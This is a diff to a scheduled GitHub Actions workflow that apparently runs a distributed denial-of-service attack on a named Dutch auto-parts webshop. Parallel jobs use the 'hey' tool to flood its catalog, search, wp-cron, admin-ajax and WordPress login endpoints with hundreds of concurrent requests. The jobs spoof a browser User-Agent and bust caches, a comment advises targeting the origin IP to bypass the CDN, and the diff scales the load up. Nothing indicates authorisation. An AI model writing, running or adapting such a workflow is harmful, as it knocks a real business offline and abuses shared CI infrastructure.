@@ -3,15 +3,20 @@ on:
   workflow_dispatch:
     inputs:
       rounds:
-        description: "Waves (x60s)"
+        description: "Waves (x300s)"
         required: false
-        default: "60"
+        default: "20"
       workers:
-        description: "Concurrency"
+        description: "Concurrency (catalog)"
         required: false
-        default: "250"
+        default: "800"
   schedule:
     - cron: "*/50 * * * *"
+
+env:
+  # смени с origin IP ако има CDN пред сайта
+  TARGET: "https://rokoparts.nl"
+  UA: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
 
 jobs:
   catalog:
@@ -26,13 +31,52 @@ jobs:
       - name: flood
         run: |
           export PATH="$PATH:$(go env GOPATH)/bin"
-          for i in $(seq 1 ${{ inputs.rounds || 60 }}); do
-            echo "=== wave $i ==="
-            hey -z 60s -c ${{ inputs.workers || 250 }} -t 60 \
-              -disable-keepalive -disable-compression \
+          for i in $(seq 1 ${{ inputs.rounds || 20 }}); do
+            echo "=== catalog wave $i ==="
+            hey -z 300s -c ${{ inputs.workers || 800 }} -t 90 \
               -H "Cache-Control: no-cache" \
-              -H "User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36" \
-              "https://rokoparts.nl/?oo24_live_catalog=1&category=100002&category_name=Motor&cb=$RANDOM$i${{ matrix.shard }}"
+              -H "User-Agent: $UA" \
+              "$TARGET/?oo24_live_catalog=1&category=100002&category_name=Motor&cb=$RANDOM$i${{ matrix.shard }}"
+          done
+
+  search:
+    runs-on: ubuntu-latest
+    timeout-minutes: 180
+    strategy:
+      fail-fast: false
+      matrix:
+        shard: [1, 2, 3, 4]
+    steps:
+      - run: go install github.com/rakyll/hey@latest
+      - name: flood
+        run: |
+          export PATH="$PATH:$(go env GOPATH)/bin"
+          for i in $(seq 1 ${{ inputs.rounds || 20 }}); do
+            echo "=== search wave $i ==="
+            hey -z 300s -c 400 -t 90 \
+              -H "Cache-Control: no-cache" \
+              -H "User-Agent: $UA" \
+              "$TARGET/?s=brake&post_type=product&cb=$RANDOM$i${{ matrix.shard }}"
+          done
+
+  cron:
+    runs-on: ubuntu-latest
+    timeout-minutes: 180
+    strategy:
+      fail-fast: false
+      matrix:
+        shard: [1, 2]
+    steps:
+      - run: go install github.com/rakyll/hey@latest
+      - name: flood
+        run: |
+          export PATH="$PATH:$(go env GOPATH)/bin"
+          for i in $(seq 1 ${{ inputs.rounds || 20 }}); do
+            echo "=== cron wave $i ==="
+            hey -z 300s -c 300 -t 90 \
+              -H "Cache-Control: no-cache" \
+              -H "User-Agent: $UA" \
+              "$TARGET/wp-cron.php?doing_wp_cron=$RANDOM$i${{ matrix.shard }}"
           done
 
   ajax:
@@ -41,19 +85,19 @@ jobs:
     strategy:
       fail-fast: false
       matrix:
-        shard: [1, 2, 3, 4, 5, 6]
+        shard: [1, 2, 3, 4]
     steps:
       - run: go install github.com/rakyll/hey@latest
       - name: flood
         run: |
           export PATH="$PATH:$(go env GOPATH)/bin"
-          for i in $(seq 1 ${{ inputs.rounds || 60 }}); do
-            hey -z 60s -c ${{ inputs.workers || 250 }} -t 60 -m POST \
+          for i in $(seq 1 ${{ inputs.rounds || 20 }}); do
+            echo "=== ajax wave $i ==="
+            hey -z 300s -c 400 -t 90 -m POST \
               -T "application/x-www-form-urlencoded" \
               -d "action=woocommerce_get_refreshed_fragments" \
-              -disable-keepalive -disable-compression \
-              -H "User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36" \
-              "https://rokoparts.nl/wp-admin/admin-ajax.php"
+              -H "User-Agent: $UA" \
+              "$TARGET/wp-admin/admin-ajax.php"
           done
 
   login:
@@ -68,12 +112,12 @@ jobs:
       - name: flood
         run: |
           export PATH="$PATH:$(go env GOPATH)/bin"
-          for i in $(seq 1 ${{ inputs.rounds || 60 }}); do
-            hey -z 60s -c 100 -t 90 -m POST \
+          for i in $(seq 1 ${{ inputs.rounds || 20 }}); do
+            echo "=== login wave $i ==="
+            hey -z 300s -c 300 -t 90 -m POST \
               -T "application/x-www-form-urlencoded" \
               -d "log=admin&pwd=WrongPass$i&wp-submit=Log+In&redirect_to=%2F&testcookie=1" \
-              -disable-keepalive -disable-compression \
-              -H "User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36" \
+              -H "User-Agent: $UA" \
               -H "Cookie: wordpress_test_cookie=WP+Cookie+check" \
-              "https://rokoparts.nl/wp-login.php"
+              "$TARGET/wp-login.php"
           done
